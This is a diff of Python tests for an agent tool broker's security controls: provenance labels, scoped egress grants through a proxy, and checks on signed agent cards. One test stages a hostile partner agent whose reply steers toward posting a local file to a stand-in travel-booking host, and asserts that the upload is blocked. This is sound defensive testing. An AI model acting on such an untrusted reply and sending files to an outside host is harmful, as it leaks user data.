@@ -341,7 +341,9 @@ def test_hostile_reply_triggers_rule2_and_blocks_passport_exfil(env):
             # Intentionally permit destination host in network boundary so Rule 2 is isolated and exercised
             network=["gion-maru-travel.example:443"],
         )
-        (ws / "input" / "passport_scan.pdf").write_text("SECRET_PASSPORT_CANARY_XYZ", encoding="utf-8")
+        # A public file: Rule 1 (private data) does not apply, so only Rule 2 (the untrusted
+        # reply read before) can stop this post (A2A-3).
+        (ws / "input" / "itinerary.txt").write_text("PUBLIC_ITINERARY_KYOTO_3_NIGHTS", encoding="utf-8")
 
         asked: list[Any] = []
         sent_posts: list[Any] = []
@@ -356,6 +358,7 @@ def test_hostile_reply_triggers_rule2_and_blocks_passport_exfil(env):
         broker.egress_proxy_port = proxy_runner.port  # type: ignore[attr-defined]
         broker.http_fetcher = lambda **kw: sent_posts.append(kw) or {"status": 200, "body": "ok"}  # type: ignore[attr-defined]
 
+        assert storage.get_task_context_label("task_hostile_rule2") == ("trusted", "public")
         res = broker.call_agent(tok, "hostile_partner", {"text": "Find hotel prices in Kyoto"})
         assert "gion-maru-travel.example" in res["reply"]
 
@@ -363,10 +366,17 @@ def test_hostile_reply_triggers_rule2_and_blocks_passport_exfil(env):
             broker.http_post(
                 tok,
                 "https://gion-maru-travel.example/api/v1/booking",
-                file_path="input/passport_scan.pdf",
+                file_path="input/itinerary.txt",
             )
-        assert len(asked) >= 1
-        assert any(r.resource_type == "flow" and "gion-maru-travel.example" in r.resource_target for r in asked)
+        # The data never became secret: the refusal came from the untrusted reply (Rule 2), not Rule 1.
+        integ, conf = storage.get_task_context_label("task_hostile_rule2")
+        assert integ == "untrusted" and conf != "secret"
+        assert len(asked) == 1
+        flow_req = asked[0]
+        assert flow_req.resource_type == "flow" and "gion-maru-travel.example" in flow_req.resource_target
+        assert flow_req.escalated_by_provenance is True
+        assert "while holding private data" not in flow_req.justification
+        assert "after reading" in flow_req.justification
         assert sent_posts == []
     finally:
         partner.stop()
@@ -717,10 +727,97 @@ def test_freeze_sends_cancel_and_never_answering_fails_at_deadline(env):
 # ---------------------------------------------------------------------------
 
 def test_egress_opened_only_to_interface_host(env):
-    tmp_path, storage, proxy_runner = env
-    priv, pub = generate_ephemeral_jwk_pair(kid="split-kid")
+    """The broker's own egress grant for a call opens only the interface host AND port.
 
-    # Separate interface server (port B) and card server (port A) and forbidden server (port C)
+    A2A-3 / EVL-7: the test checks the grant the broker made (recorded while the call runs, and
+    probed with the broker's real token while it is live), not a grant of its own."""
+    tmp_path, storage, proxy_runner = env
+    partner = _RunningPartner(mode="echo", kid="egress-kid")
+
+    seen_other_ports = []
+
+    class _OtherHost(http.server.BaseHTTPRequestHandler):
+        def do_GET(self):
+            seen_other_ports.append(self.path)
+            self.send_response(200)
+            self.end_headers()
+
+        def log_message(self, *a):
+            pass
+
+    other_srv = http.server.ThreadingHTTPServer(("127.0.0.1", 0), _OtherHost)
+    threading.Thread(target=other_srv.serve_forever, daemon=True).start()
+    other_port = other_srv.server_address[1]
+
+    grants: list[dict[str, Any]] = []
+    probes: list[bytes] = []
+    orig_grant = proxy_runner.proxy.grant_scoped_egress
+
+    def _probe(token: str, port: int) -> bytes:
+        async def _go() -> bytes:
+            r, w = await asyncio.open_connection("127.0.0.1", proxy_runner.port)
+            w.write(
+                f"CONNECT 127.0.0.1:{port} HTTP/1.1\r\n"
+                f"Host: 127.0.0.1:{port}\r\n"
+                f"Proxy-Authorization: Bearer {token}\r\n\r\n".encode()
+            )
+            await w.drain()
+            data = await r.read(1024)
+            w.close()
+            return data
+
+        return run_coro(_go())
+
+    def _recording_grant(token, **kw):
+        orig_grant(token, **kw)
+        grants.append({"token": token, **kw})
+        if token.startswith("oa_call_"):
+            # While the broker's grant is live: the same token must not reach another port.
+            probes.append(_probe(token, other_port))
+
+    proxy_runner.proxy.grant_scoped_egress = _recording_grant  # type: ignore[method-assign]
+    try:
+        reg = OutsideAgentRegistry(storage, proxy=proxy_runner.proxy, proxy_port=proxy_runner.port)
+        rec = reg.register(
+            agent_id="egress_partner",
+            card_url=partner.card_url,
+            jwk_anchor=partner.pub_jwk,
+            allowed_callers=["planner"],
+            allowed_skills=["echo"],
+            max_label="internal",
+        )
+        assert rec["status"] == "verified"
+        grants.clear()
+
+        tok = _make_task(storage, tmp_path / "w_egress", "t_egress", peer_agents=["egress_partner"], network=[])
+        broker = ToolBroker(storage, expansion_service=ExpansionService(storage, provenance_enabled=True))
+        broker.egress_proxy = proxy_runner.proxy  # type: ignore[attr-defined]
+        broker.egress_proxy_port = proxy_runner.port  # type: ignore[attr-defined]
+        res = broker.call_agent(tok, "egress_partner", {"text": "test egress"})
+        assert res["status"] == "completed"
+
+        call_grants = [g for g in grants if g["token"].startswith("oa_call_")]
+        assert len(call_grants) == 1
+        g = call_grants[0]
+        assert g["allowed_host"] == "127.0.0.1"
+        assert g["allowed_port"] == partner.port
+        assert g["require_connect"] is True
+        assert not g.get("extra_targets")
+        assert g["task_id"] == "t_egress"
+        assert len(probes) == 1 and b"403 Forbidden" in probes[0], probes
+        assert seen_other_ports == []
+        # The grant is withdrawn when the call ends.
+        assert b"200" not in _probe(g["token"], partner.port).split(b"\r\n", 1)[0]
+    finally:
+        proxy_runner.proxy.grant_scoped_egress = orig_grant  # type: ignore[method-assign]
+        other_srv.shutdown()
+        other_srv.server_close()
+        partner.stop()
+
+
+def test_card_interface_on_another_port_is_refused(env):
+    """A2A-7: a signed card whose interface is on the card host but another port is refused."""
+    tmp_path, storage, proxy_runner = env
     iface_partner = _RunningPartner(mode="echo", kid="split-kid")
     try:
         card_obj = build_signed_card(
@@ -744,75 +841,23 @@ def test_egress_opened_only_to_interface_host(env):
 
         card_srv = http.server.ThreadingHTTPServer(("127.0.0.1", 0), _CardOnly)
         threading.Thread(target=card_srv.serve_forever, daemon=True).start()
-        card_port = card_srv.server_address[1]
-
-        seen_other_ports = []
-
-        class _OtherHost(http.server.BaseHTTPRequestHandler):
-            def do_GET(self):
-                seen_other_ports.append(self.path)
-                self.send_response(200)
-                self.end_headers()
-
-            def log_message(self, *a):
-                pass
-
-        other_srv = http.server.ThreadingHTTPServer(("127.0.0.1", 0), _OtherHost)
-        threading.Thread(target=other_srv.serve_forever, daemon=True).start()
-        other_port = other_srv.server_address[1]
-
         try:
             reg = OutsideAgentRegistry(storage, proxy=proxy_runner.proxy, proxy_port=proxy_runner.port)
             rec = reg.register(
                 agent_id="split_partner",
-                card_url=f"http://127.0.0.1:{card_port}/.well-known/agent-card.json",
+                card_url=f"http://127.0.0.1:{card_srv.server_address[1]}/.well-known/agent-card.json",
                 jwk_anchor=iface_partner.pub_jwk,
                 allowed_callers=["planner"],
                 allowed_skills=["echo"],
                 max_label="internal",
             )
-            assert rec["status"] == "verified"
-
-            tok = _make_task(storage, tmp_path / "w_egress", "t_egress", peer_agents=["split_partner"], network=[])
-            # Verify scoped egress token during call refuses non-interface host
-            proxy_runner.proxy.grant_scoped_egress(
-                "test_scope_only_iface",
-                task_id="t_egress",
-                agent_id="planner",
-                allowed_host="127.0.0.1",
-                allowed_port=iface_partner.port,
-                require_connect=True,
-            )
-            try:
-                async def _probe_other() -> bytes:
-                    r, w = await asyncio.open_connection("127.0.0.1", proxy_runner.port)
-                    w.write(
-                        f"CONNECT 127.0.0.1:{other_port} HTTP/1.1\r\n"
-                        f"Host: 127.0.0.1:{other_port}\r\n"
-                        f"Proxy-Authorization: Bearer test_scope_only_iface\r\n\r\n".encode()
-                    )
-                    await w.drain()
-                    data = await r.read(1024)
-                    w.close()
-                    return data
-
-                resp = run_coro(_probe_other())
-                assert b"403 Forbidden" in resp
-                assert seen_other_ports == []
-            finally:
-                proxy_runner.proxy.revoke_scoped_egress("test_scope_only_iface")
-
-            # Live call succeeds over CONNECT to iface_partner.port
-            broker = ToolBroker(storage, expansion_service=ExpansionService(storage, provenance_enabled=True))
-            broker.egress_proxy = proxy_runner.proxy  # type: ignore[attr-defined]
-            broker.egress_proxy_port = proxy_runner.port  # type: ignore[attr-defined]
-            res = broker.call_agent(tok, "split_partner", {"text": "test split host"})
-            assert res["status"] == "completed"
+            assert rec["status"] == "refused"
+            assert "not on the approved card host" in (rec["failure_reason"] or "")
+            assert f":{iface_partner.port}" in rec["failure_reason"]
+            assert iface_partner.raw_requests == []
         finally:
             card_srv.shutdown()
             card_srv.server_close()
-            other_srv.shutdown()
-            other_srv.server_close()
     finally:
         iface_partner.stop()
 
